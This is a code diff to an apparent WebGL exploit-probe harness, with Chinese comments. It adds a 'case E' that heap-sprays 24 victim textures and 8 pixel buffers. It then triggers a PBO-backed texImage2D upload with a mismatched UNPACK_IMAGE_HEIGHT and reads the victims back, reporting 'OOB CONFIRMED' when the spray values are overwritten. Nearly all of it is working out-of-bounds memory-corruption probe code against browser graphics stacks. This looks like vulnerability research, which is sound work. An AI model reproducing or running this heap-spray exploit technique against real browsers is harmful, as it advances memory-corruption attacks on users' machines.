@@ -164,6 +164,77 @@ async function caseC(g){
   if(t[1]>0) say('*** OOB CONFIRMED (case C) ***','ok');
 }
 
+/* -------- case E: spray 一批 victim，提高 OOB 命中率 -------- */
+async function caseE(g){
+  say('');
+  say('=== CASE E: spray 24 victims + PBO OOB ===','hl');
+  var W=256,H=256;
+  var vics=[];
+  /* 先建 24 个 256x256 RGBA victim，内容各不相同 */
+  for(var i=0;i<24;i++){
+    var tx=g.createTexture();
+    g.bindTexture(g.TEXTURE_2D,tx);
+    g.texParameteri(g.TEXTURE_2D,g.TEXTURE_MIN_FILTER,g.NEAREST);
+    g.texParameteri(g.TEXTURE_2D,g.TEXTURE_MAG_FILTER,g.NEAREST);
+    var d=new Uint8Array(W*H*4);
+    d.fill(0x11 + i);          /* 每个 victim 用不同填充值 */
+    g.texImage2D(g.TEXTURE_2D,0,g.RGBA,W,H,0,g.RGBA,g.UNSIGNED_BYTE,d);
+    vics.push({tex:tx, fill:0x11+i});
+  }
+  if(chk(g,'spray victims')) return;
+  say('24 victims sprayed (fills 0x11..0x28)');
+
+  /* 中间再插一些 buffer 撑开堆 */
+  var pbos=[];
+  for(var k=0;k<8;k++){
+    var pb=g.createBuffer();
+    g.bindBuffer(g.PIXEL_UNPACK_BUFFER,pb);
+    var pd=new Uint8Array(W*H*4); pd.fill(0x3C);
+    g.bufferData(g.PIXEL_UNPACK_BUFFER,pd,g.STATIC_DRAW);
+    pbos.push(pb);
+  }
+  if(chk(g,'spray pbos')) return;
+  say('8 PBOs sprayed (0x3C)');
+
+  /* 触发：绑定最后一个 PBO，UNPACK_IMAGE_HEIGHT=16，上传 256x256 RGBA */
+  g.bindBuffer(g.PIXEL_UNPACK_BUFFER, pbos[pbos.length-1]);
+  g.pixelStorei(g.UNPACK_IMAGE_HEIGHT,16);
+  g.pixelStorei(g.UNPACK_ALIGNMENT,4);
+  var bomb=g.createTexture();
+  g.bindTexture(g.TEXTURE_2D,bomb);
+  g.texParameteri(g.TEXTURE_2D,g.TEXTURE_MIN_FILTER,g.NEAREST);
+  g.texParameteri(g.TEXTURE_2D,g.TEXTURE_MAG_FILTER,g.NEAREST);
+  g.texImage2D(g.TEXTURE_2D,0,g.RGBA,W,H,0,g.RGBA,g.UNSIGNED_BYTE,0);
+  var e=chk(g,'caseE texImage2D(PBO)');
+  g.bindBuffer(g.PIXEL_UNPACK_BUFFER,null);
+  if(e){ say('  -> rejected','warn'); return; }
+  g.finish();
+  await sleep(400);
+
+  /* 逐个读回，看谁的填充值被 0x3C 覆盖 */
+  var hit=0, changed=[];
+  for(var j=0;j<vics.length;j++){
+    var back=readTex(g,vics[j].tex,W,H);
+    if(!back) continue;
+    var same=0, threec=0, other=0;
+    for(var q=0;q<back.length;q+=4){
+      if(back[q]===vics[j].fill) same++;
+      else if(back[q]===0x3C) threec++;
+      else other++;
+    }
+    if(other>0 || threec>0){
+      changed.push('#'+j+' fill=0x'+vics[j].fill.toString(16)+' same='+same+' 3C='+threec+' other='+other);
+      if(threec>0) hit++;
+    }
+  }
+  say('spray result: hits(0x3C)='+hit+' changed='+changed.length);
+  changed.slice(0,10).forEach(function(s){ say('  '+s, hit>0?'ok':'warn'); });
+  rep('O2-E','hits='+hit+' changed='+changed.length+' :: '+changed.slice(0,6).join(' | '));
+  if(hit>0) say('*** OOB CONFIRMED via spray (case E) ***','ok');
+  else if(changed.length>0) say('* some victims changed, inspect *','warn');
+  else say('spray intact -> no OOB reach', 'warn');
+}
+
 /* -------- case D: 3D texture，UNPACK_IMAGE_HEIGHT 真正生效 -------- */
 async function caseD(g){
   say('');
@@ -215,6 +286,7 @@ async function run(){
   try{ await caseB(g); }catch(e){ say('B EXC '+e.message,'err'); }
   try{ await caseC(g); }catch(e){ say('C EXC '+e.message,'err'); }
   try{ await caseD(g); }catch(e){ say('D EXC '+e.message,'err'); }
+  try{ await caseE(g); }catch(e){ say('E EXC '+e.message,'err'); }
 
   say('');
   say('全部完成。把上面整块贴给 lead。','ok');
